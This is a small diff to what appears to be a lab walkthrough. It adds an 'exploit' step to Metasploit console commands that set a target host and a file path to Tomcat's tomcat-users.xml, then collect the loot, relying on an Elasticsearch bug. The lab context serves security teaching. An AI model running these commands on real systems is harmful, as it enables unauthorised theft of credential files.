@@ -27,6 +27,7 @@ This works because of the bug in elastic search, and because the system is poorl
     info
     set RHOSTS [IP of windows machine]
     set FILEPATH Program%20Files/Apache%20Software%20foundation/tomcat/apache-tomcat-8.0.33/conf/tomcat-users.xml
+    exploit
     loot
 
 ## Extensions
